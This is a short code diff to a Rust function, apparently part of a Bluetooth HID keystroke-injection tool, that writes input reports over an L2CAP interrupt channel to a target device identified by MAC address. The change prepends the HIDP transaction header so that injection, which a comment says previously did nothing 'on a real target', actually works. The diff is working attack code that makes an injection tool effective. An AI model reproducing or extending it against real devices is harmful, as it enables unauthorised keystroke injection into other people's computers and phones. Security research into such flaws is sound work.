@@ -81,10 +81,19 @@ pub async fn inject_l2cap(mac: &str, steps: &[HidStep], base_delay_ms: u64) -> R
             for step in &steps_owned {
                 match step {
                     HidStep::Report(report) => {
+                        // Bluetooth HIDP requires a 1-byte transaction
+                        // header (0xA1 = DATA/Input-Report) in front of
+                        // every payload on the Interrupt channel -- a raw
+                        // USB HID boot report alone is not a valid HIDP
+                        // PDU. See hid::hidp_wire_report's doc comment for
+                        // why this was the actual reason injection
+                        // reported success while doing nothing on a real
+                        // target.
+                        let wire = crate::hid::hidp_wire_report(report);
                         let n = libc::write(
                             intr_fd,
-                            report.as_ptr() as *const libc::c_void,
-                            report.len(),
+                            wire.as_ptr() as *const libc::c_void,
+                            wire.len(),
                         );
                         if n < 0 {
                             anyhow::bail!(
